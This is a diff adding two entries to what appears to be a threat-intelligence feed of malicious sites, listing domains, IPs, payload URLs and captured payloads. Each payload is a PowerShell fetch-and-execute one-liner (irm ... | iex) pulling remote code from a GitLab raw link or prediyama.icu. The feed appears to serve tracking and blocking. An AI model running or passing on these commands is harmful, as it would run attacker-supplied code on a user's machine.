@@ -68,5 +68,46 @@
     ],
     "ReportId": "cmxsa9wxt05pw0omlcydqc5mb",
     "ScannedAt": "2026-12-18T01:02:18.652000+00:00"
+  },
+  {
+    "UrlDomain": "agenmuh.cyou",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsglui8060a0omlfw1hm3yf",
+    "ScannedAt": "2026-12-18T03:59:33.111000+00:00"
+  },
+  {
+    "UrlDomain": "loookingeye.unaux.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d"
+    ],
+    "IP": [
+      "185.27.134.219"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d"
+    ],
+    "ReportId": "cmxsfrown05tt0oml0xguqyqu",
+    "ScannedAt": "2026-12-18T03:36:06.061000+00:00"
   }
 ]
